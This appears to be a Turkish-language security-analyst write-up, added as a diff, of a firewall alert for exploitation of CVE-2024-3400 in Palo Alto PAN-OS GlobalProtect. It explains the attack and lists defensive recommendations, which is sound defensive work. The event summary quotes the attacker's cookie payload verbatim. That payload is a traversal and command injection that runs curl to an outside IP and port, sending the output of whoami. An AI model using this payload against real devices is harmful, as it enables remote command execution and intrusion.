@@ -1,0 +1,24 @@
+Olay Özeti  
+EventID: 249  
+Event Time: Apr 18, 2024, 03:09 AM  
+Hostname: PA-Firewall-01  
+Destination IP Address: 172.16.17.139  
+Source IP Address: 144.172.79.92  
+HTTP Request Method: POST  
+Requested URL: 172.16.17.139/global-protect/login.esp  
+Cookie: SESSID=./../../../opt/panlogs/tmp/device_telemetry/hour/aaa`curl${IFS}144.172.79.92:4444?user=$(whoami)  
+Device Action: Allowed  
+Alert Trigger Reason: Characteristics exploit pattern detected on cookie and request, indicative of exploitation of the CVE-2024-3400 vulnerability.
+
+Olayın Analizi  
+Bu uyarı, **Palo Alto Networks PAN-OS** yazılımındaki kritik bir **command injection** zafiyetinin (CVE-2024-3400) kullanılarak gerçekleştirilen saldırıyı işaret etmektedir. Saldırgan, **global-protect/login.esp** URL’sine yönelik bir **POST** isteği göndererek, **cookie** parametresinde **command injection** ile zararlı bir komut enjekte etmiştir. Enjekte edilen komut, hedef sistemde **curl** komutunu çalıştırarak saldırganın belirttiği IP adresine (**144.172.79.92:4444**) geri bağlantı sağlamayı amaçlamaktadır. Bu saldırı, **command injection** zafiyetinden yararlanarak kötü niyetli komutların çalıştırılmasına izin vermektedir.  
+
+Sonuç ve Öneriler  
+Şüpheli Aktivite: **CVE-2024-3400** zafiyetinden yararlanılarak **command injection** saldırısı gerçekleştirilmiş olabilir.  
+Öneriler:  
+- **PAN-OS** yazılımının en son güvenlik güncellemeleriyle yamanması gereklidir.  
+- Sistem üzerindeki **cookie** parametrelerini ve HTTP isteklerini düzenli olarak izlemek, zararlı girişimleri tespit etmek için önemlidir.  
+- **Command injection** türündeki zafiyetlere karşı güvenlik önlemleri alınmalıdır. Bu tür güvenlik açıklarına karşı **input sanitization** ve **output encoding** gibi teknikler kullanılabilir.  
+- **Firewall** ve **IDS/IPS** sistemleri, bu tür exploitleri engellemek için etkinleştirilmelidir.  
+- **Backdoor bağlantılar** için, ağ trafiği dikkatle incelenmeli ve şüpheli IP adreslerine karşı eylemler alınmalıdır.  
+- **Vulnerability management** süreci oluşturulmalı, bilinen zafiyetlere karşı düzenli taramalar yapılmalıdır.
